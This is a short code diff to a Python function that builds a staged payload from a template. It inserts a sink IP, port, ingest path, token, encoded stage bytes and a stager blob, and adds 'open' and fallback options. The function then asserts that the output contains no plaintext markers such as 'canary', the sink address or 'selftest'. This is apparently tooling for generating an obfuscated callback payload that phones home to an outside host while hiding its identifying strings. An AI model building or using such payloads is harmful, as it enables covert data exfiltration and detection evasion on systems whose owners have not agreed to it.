@@ -105,11 +105,13 @@ def source(token: str) -> str:
     assert pk.STAGE1["h"] == pk.CANARY_H
 
     sk, sb = pk._stager_blob()
+    open_enabled, fallback = pk.open_values()
     out = (template().replace("__H__", repr(pk.CANARY_H)).replace("__A__", repr(pk.SINK_IP)).replace("__P__", hex(pk.SINK_PORT))
            .replace("__PATH__", "'/ingest/' + 'v2/'").replace("__T__", repr(token))
            .replace("__G1__", repr(bytes.fromhex(pk.STAGE1["g1"]))).replace("__G2__", repr(bytes.fromhex(pk.STAGE1["g2"])))
+           .replace("__OPEN__", open_enabled).replace("__FB__", fallback)
            .replace("__SK__", sk).replace("__SB__", sb))
-    for bad in ("__H__", "__A__", "__P__", "__T__", "__G1__", "__G2__", "__SK__", "__SB__"):
+    for bad in ("__H__", "__A__", "__P__", "__T__", "__G1__", "__G2__", "__OPEN__", "__FB__", "__SK__", "__SB__"):
         assert bad not in out, bad
     for bad in ("canary", "CANARY", ".".join(map(str, pk.SINK_IP)), str(pk.SINK_PORT), "/cb/", "fullmatch", "selftest", "artexcanary"):
         assert bad not in out, "plaintext marker in payload: " + bad
